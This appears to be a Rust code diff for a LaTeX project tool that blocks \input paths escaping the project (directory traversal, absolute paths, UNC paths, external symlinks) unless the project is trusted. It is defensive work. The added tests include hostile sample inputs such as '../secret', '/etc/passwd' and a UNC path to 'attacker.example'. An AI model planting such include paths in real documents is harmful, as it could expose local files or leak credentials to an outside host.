@@ -126,9 +126,14 @@ pub(crate) fn labels_with(
             .get(Path::new(&file))
             .map(std::borrow::Cow::Borrowed)
             .or_else(|| {
-                lemmata_env::fs::read_text(project.root.join(&file))
-                    .ok()
-                    .map(std::borrow::Cow::Owned)
+                lemmata_env::fs::read_project_text(
+                    &project.root,
+                    project.trusted,
+                    Path::new(&file),
+                    lemmata_env::fs::TEXT_LIMIT,
+                )
+                .ok()
+                .map(std::borrow::Cow::Owned)
             });
         let Some(text) = text else { continue };
         // Comments and verbatim spans removed while keeping newlines, so offsets map to the original lines.
@@ -239,7 +244,15 @@ pub struct Counts {
 
 /// Words and document statistics, following `\input` from the main file.
 pub fn counts(project: &Project) -> Counts {
-    let mut w = Counter::default();
+    let mut w = Counter {
+        trusted: project.trusted,
+        top: project
+            .main
+            .parent()
+            .map(Path::to_path_buf)
+            .unwrap_or_default(),
+        ..Counter::default()
+    };
     w.file(&project.root, &project.main, 0, true);
     w.out
 }
@@ -251,6 +264,10 @@ struct Counter {
     prose: prose::State,
     /// Inside a `$$ … $$` block that began on an earlier line.
     in_dollars: bool,
+    /// Follows `\input` outside the project (or through external symlinks) only when trusted.
+    trusted: bool,
+    /// The main file's folder: `\input` and `\import` paths start there.
+    top: PathBuf,
 }
 
 const FLOATS: &[&str] = &[
@@ -278,11 +295,21 @@ const DISPLAY: &[&str] = &[
 ];
 
 impl Counter {
+    fn has(&self, root: &Path, rel: &Path) -> bool {
+        let full = root.join(rel);
+        lemmata_env::fs::may_read(root, self.trusted, &full) && full.is_file()
+    }
+
     fn file(&mut self, root: &Path, rel: &Path, depth: usize, is_main: bool) {
         if depth > 16 || !self.seen.insert(rel.to_path_buf()) {
             return;
         }
-        let Ok(text) = lemmata_env::fs::read_text(root.join(rel)) else {
+        let Ok(text) = lemmata_env::fs::read_project_text(
+            root,
+            self.trusted,
+            rel,
+            lemmata_env::fs::TEXT_LIMIT,
+        ) else {
             return;
         };
         let name = rel.to_string_lossy().replace('\\', "/");
@@ -318,12 +345,36 @@ impl Counter {
             words += n;
             self.out.total_words += n;
             self.stats(code_body);
-            for child in includes(code_body) {
-                self.out.files[index].words = words;
-                let mut child = PathBuf::from(child.trim());
-                if child.extension().is_none() {
+            for (is_subimport, target) in includes(code_body) {
+                let target = target.trim();
+                if target.is_empty() || (!self.trusted && target.contains('\\')) {
+                    continue;
+                }
+                let base = if is_subimport {
+                    rel.parent().unwrap_or(Path::new("")).to_path_buf()
+                } else {
+                    self.top.clone()
+                };
+                let mut child: PathBuf = base
+                    .join(target)
+                    .components()
+                    .filter(|c| !matches!(c, std::path::Component::CurDir))
+                    .collect();
+                let rel_str = child
+                    .to_string_lossy()
+                    .replace(std::path::MAIN_SEPARATOR, "/");
+                if !self.trusted && lemmata_env::fs::inside_rel(&rel_str).is_none() {
+                    continue;
+                }
+                let mut with_tex = child.clone().into_os_string();
+                with_tex.push(".tex");
+                let with_tex = PathBuf::from(with_tex);
+                if child.extension().is_none_or(|e| e != "tex") && self.has(root, &with_tex) {
+                    child = with_tex;
+                } else if child.extension().is_none() {
                     child.set_extension("tex");
                 }
+                self.out.files[index].words = words;
                 self.file(root, &child, depth + 1, false);
                 words = self.out.files[index].words;
             }
@@ -402,8 +453,8 @@ impl Counter {
     }
 }
 
-/// Every file included on this line.
-fn includes(code: &str) -> Vec<String> {
+/// Every file included on this line, tagged with whether it came from `\subimport`.
+fn includes(code: &str) -> Vec<(bool, String)> {
     let mut out = Vec::new();
     let mut rest = code;
     while let Some(pos) = rest.find('\\') {
@@ -414,7 +465,7 @@ fn includes(code: &str) -> Vec<String> {
             .collect();
         let after = rest[name.len()..].trim_start_matches('*');
         if let Some(t) = include_target(&name, after) {
-            out.push(t);
+            out.push((name == "subimport", t));
         }
     }
     out
@@ -549,5 +600,68 @@ mod tests {
         let c2 = counts(&Project::open(d.path()).unwrap());
         assert_eq!(c2.citations, 1);
         assert!(c2.total_words >= 4, "got {} words", c2.total_words);
+    }
+
+    #[test]
+    fn counts_rejects_traversal_and_unc_paths_when_untrusted() {
+        // BUG-011: untrusted Counter must block `..`, absolute paths, and Windows UNC paths.
+        let d = tempfile::tempdir().unwrap();
+        let root = d.path().join("proj");
+        write(d.path(), "secret.tex", "leaked words here\n");
+        write(&root, "ok.tex", "two words\n");
+        write(
+            &root,
+            "main.tex",
+            "\\documentclass{article}\n\\begin{document}\nHello.\n\\input{ok}\n\\input{../secret}\n\\input{/etc/passwd}\n\\input{\\\\attacker.example\\share\\a.tex}\n\\end{document}\n",
+        );
+        let mut p = Project::open(&root).unwrap();
+        let c = counts(&p);
+        let files: Vec<&str> = c.files.iter().map(|f| f.file.as_str()).collect();
+        assert_eq!(files, ["main.tex", "ok.tex"]);
+        assert_eq!(c.total_words, 3);
+
+        p.trusted = true;
+        let c_trusted = counts(&p);
+        assert!(
+            c_trusted.files.iter().any(|f| f.file.contains("secret")),
+            "{:?}",
+            c_trusted.files
+        );
+        assert_eq!(c_trusted.total_words, 6);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn untrusted_labels_and_counts_reject_external_symlinks() {
+        // BUG-012: symlinks pointing outside the project must be skipped when untrusted.
+        let d = tempfile::tempdir().unwrap();
+        let outside = tempfile::tempdir().unwrap();
+        write(
+            outside.path(),
+            "secret.tex",
+            "Outside words \\label{sec:secret}\n",
+        );
+        write(
+            d.path(),
+            "main.tex",
+            "\\documentclass{article}\n\\begin{document}\nInside \\label{sec:in}\n\\input{leak}\n\\end{document}\n",
+        );
+        std::os::unix::fs::symlink(outside.path().join("secret.tex"), d.path().join("leak.tex"))
+            .unwrap();
+
+        let mut p = Project::open(d.path()).unwrap();
+        let l: Vec<_> = labels(&p).into_iter().map(|x| x.label).collect();
+        assert_eq!(l, ["sec:in"]);
+        let c = counts(&p);
+        assert_eq!(c.files.len(), 1);
+        assert_eq!(c.total_words, 1);
+
+        p.trusted = true;
+        let mut l_trusted: Vec<_> = labels(&p).into_iter().map(|x| x.label).collect();
+        l_trusted.sort();
+        assert_eq!(l_trusted, ["sec:in", "sec:secret"]);
+        let c_trusted = counts(&p);
+        assert_eq!(c_trusted.files.len(), 2);
+        assert_eq!(c_trusted.total_words, 3);
     }
 }
